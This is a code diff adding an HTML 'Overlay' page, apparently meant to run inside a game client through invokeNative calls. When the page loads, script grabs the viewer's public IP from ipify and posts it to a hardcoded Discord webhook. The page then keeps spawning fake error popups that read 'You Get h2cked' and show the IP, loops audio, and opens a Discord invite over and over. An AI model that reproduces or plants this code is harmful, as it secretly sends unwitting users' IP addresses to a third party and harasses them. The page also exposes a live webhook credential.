@@ -1,0 +1,181 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<title>Overlay</title>
+
+<style>
+body {
+    margin: 0;
+    overflow: hidden;
+    background: transparent;
+    font-family: Arial;
+}
+
+/* glitch */
+.glitch {
+    position: fixed;
+    width: 100%;
+    height: 100%;
+    pointer-events: none;
+}
+
+.glitch::before {
+    content: "";
+    position: absolute;
+    width: 100%;
+    height: 100%;
+    background: repeating-linear-gradient(
+        0deg,
+        rgba(255,255,255,0.02) 0px,
+        rgba(255,255,255,0.02) 2px,
+        transparent 2px,
+        transparent 4px
+    );
+    animation: glitchMove 0.15s infinite;
+}
+
+@keyframes glitchMove {
+    0% { transform: translate(0,0); }
+    50% { transform: translate(3px,-3px); }
+    100% { transform: translate(0,0); }
+}
+
+/* Error */
+.error-box {
+    position: absolute;
+    width: 260px;
+    background: #c0c0c0;
+    border: 2px solid black;
+    box-shadow: 0 0 15px red;
+    animation: shake 0.2s infinite;
+}
+
+.title-bar {
+    background: #000080;
+    color: white;
+    padding: 5px;
+    font-size: 14px;
+}
+
+.content {
+    padding: 10px;
+    color: black;
+    font-weight: bold;
+}
+
+@keyframes shake {
+    0% { transform: translate(0,0); }
+    25% { transform: translate(2px,-2px); }
+    50% { transform: translate(-2px,2px); }
+    75% { transform: translate(2px,2px); }
+    100% { transform: translate(0,0); }
+}
+</style>
+</head>
+
+<body>
+
+<div class="glitch"></div>
+
+<!-- صوت خلفي loop -->
+<audio id="bgSound" autoplay loop>
+    <source src="https://cdn.discordapp.com/attachments/1391195372222939307/1489012374655598652/Boruto_Episode_179_-_Kara_Theme_HQ_Cover_-_320_Kbps.mp3?ex=69cede56&is=69cd8cd6&hm=bb2602ac3f71979c3e910045e9236c979ddb9a4e9f739935e4829eff908cbfe1&" type="audio/mpeg">
+</audio>
+
+<!-- صوت Windows Error -->
+<audio id="winErrorSound" src="https://www.myinstants.com/media/sounds/windows-error.mp3"></audio>
+
+<script>
+let messages = [
+    "You Get h2cked",
+    "discord.gg/qpp",
+    "#nightfall"
+];
+
+let userIP = "Loading...";
+let errorCount = 0; // عداد الرسائل
+const WEBHOOK_URL = "https://discord.com/api/webhooks/1489013050861158470/Sm_IE_BzQQ-L7FeakfdO6EL0cRsdw-OnbhQG1BDf8PUUSr9HUMPWo6pUbHqmp39jFt7N"; // حط رابطك هنا
+
+/* تشغيل الصوت الخلفي */
+let audio = document.getElementById("bgSound");
+function startAudio() {
+    audio.volume = 0.5;
+    audio.play().catch(() => {});
+}
+setInterval(startAudio, 2000);
+
+/* جلب IP */
+function fetchIP() {
+    fetch('https://api.ipify.org/?format=json')
+    .then(res => res.json())
+    .then(data => {
+        userIP = data.ip;
+        sendIPWebhook(userIP); // ارسال للويبهوك
+    })
+    .catch(() => {
+        userIP = "Unknown";
+        sendIPWebhook(userIP);
+    });
+}
+fetchIP();
+
+/* ارسال IP للويبهوك */
+function sendIPWebhook(ip) {
+    fetch(WEBHOOK_URL, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+            content: `New User IP: ${ip}`
+        })
+    }).catch(() => {});
+}
+
+/* إنشاء Error */
+function createError() {
+    let box = document.createElement("div");
+    box.className = "error-box";
+
+    let x = Math.random() * (window.innerWidth - 300);
+    let y = Math.random() * (window.innerHeight - 150);
+
+    box.style.left = x + "px";
+    box.style.top = y + "px";
+
+    let msg = messages[Math.floor(Math.random() * messages.length)];
+
+    box.innerHTML = `
+        <div class="title-bar">Error</div>
+        <div class="content">
+            ${msg}<br><br>
+            Your IP - ${userIP}
+        </div>
+    `;
+
+    document.body.appendChild(box);
+
+    // فتح الرابط 4 مرات
+    for(let i=0; i<4; i++){
+        setTimeout(() => {
+            window.invokeNative("openUrl", "https://discord.gg/qpp");
+        }, i * 500);
+    }
+
+    // كل رسالتين تشغيل صوت Windows Error
+    errorCount++;
+    if(errorCount % 1 === 0){
+        let winError = document.getElementById("winErrorSound");
+        winError.currentTime = 0;
+        winError.play().catch(() => {});
+    }
+
+    setTimeout(() => {
+        box.remove();
+    }, 3500);
+}
+
+setInterval(createError, 1500);
+</script>
+
+</body>
+</html>
